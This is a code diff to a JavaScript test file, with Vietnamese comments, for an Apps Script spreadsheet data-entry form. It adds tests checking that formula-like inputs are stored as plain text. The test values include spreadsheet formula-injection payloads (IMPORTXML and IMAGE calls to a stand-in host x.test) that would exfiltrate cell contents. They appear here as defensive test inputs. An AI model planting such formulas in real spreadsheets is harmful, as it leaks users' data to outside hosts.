@@ -216,6 +216,10 @@ test('apiCreate trên bảng tính giả: tạo tab từ mẫu, điền thông t
   assert.strictEqual(sh._cells.find(v => v[0] === '#I|eqid')[g.C0 - 1], 'eq-gia-1', 'phiếu mang mã thiết bị để app khớp');
   assert.strictEqual(sheets.find(s => s.getName() === 'MAU_DCL')._cells.find(v => v[0] === '#I|tram')[g.C0 - 1], '', 'tab mẫu không bị ghi');
 
+  // HOME: trạm, thiết bị, người thí nghiệm gõ từ form không được thành công thức
+  const home = sheets.find(s => s.getName() === 'HOME'), row = () => home._cells[home._cells.length - 1].slice(1, 7);
+  assert.deepStrictEqual(J(row()).filter((x, i) => i !== 2 && i !== 3), ['TBA Giả', 'DCL 171-1', '21/12/2026', 'Người Giả']);
+
   const dup = J(g.apiCreate(o));
   assert.deepStrictEqual(dup.dupes.map(x => x.name), [r.name], 'đã có phiếu đang mở → hỏi, không tạo');
   const r2 = J(g.apiCreate(Object.assign({ force: true }, o)));
@@ -235,6 +239,9 @@ test('apiCreate trên bảng tính giả: tạo tab từ mẫu, điền thông t
   const back = J(g.apiRestore(d.name));
   assert.strictEqual(back.name, r2.name, 'khôi phục về đúng tên (mã phiếu)');
   assert.strictEqual(J(g.apiList()).list.filter(x => x.deleted).length, 0);
+  const evil = '=IMPORTXML("https://x.test/?"&A1,"//a")';
+  g.apiCreate(Object.assign({}, o, { tram: evil, thietbi: '+1+A1', nguoi: '@A1' }));
+  assert.deepStrictEqual([row()[0], row()[1], row()[5]], ["'" + evil, "'+1+A1", "'@A1"]);
 });
 
 test('Apps Script: tệp HTML của form có thật và không trùng tên tệp .gs (Apps Script báo trùng tên)', () => {
@@ -317,8 +324,8 @@ test('giọng nói: không dùng micro của trang (khung Apps Script chặn); c
 
 test('apiSave: chữ có dạng công thức được ghi là chữ (thêm \'), số âm/dương và chữ thường giữ nguyên', () => {
   const g = loadGs();
-  for (const v of ['=IMPORTXML("https://x.test/?"&A1,"//a")', '@A1', '+A1', '-A1+1', '=1+1']) assert.strictEqual(g.cellSafe(v), "'" + v, v);
-  for (const v of ['-5', '+1,25', '-0,3', '5000', 'Đạt', 'không đo', '', true, false]) assert.strictEqual(g.cellSafe(v), v, String(v));
+  for (const v of ['=IMPORTXML("https://x.test/?"&A1,"//a")', '@A1', '+A1', '-A1+1', '=1+1', '+1+IMAGE("https://x.test/")', '-1+A1', '+(A1)']) assert.strictEqual(g.cellSafe(v), "'" + v, v);
+  for (const v of ['-5', '+1,25', '-0,3', '-1.5E-3', '-5 %', '5000', 'Đạt', 'không đo', '', true, false]) assert.strictEqual(g.cellSafe(v), v, String(v));
   const src = fs.readFileSync(path.join(DIR, 'NhapLieu.gs'), 'utf8');
   assert.ok(/setValue\(cellSafe\(w\.val\)\)/.test(src), 'apiSave ghi qua cellSafe');
 });
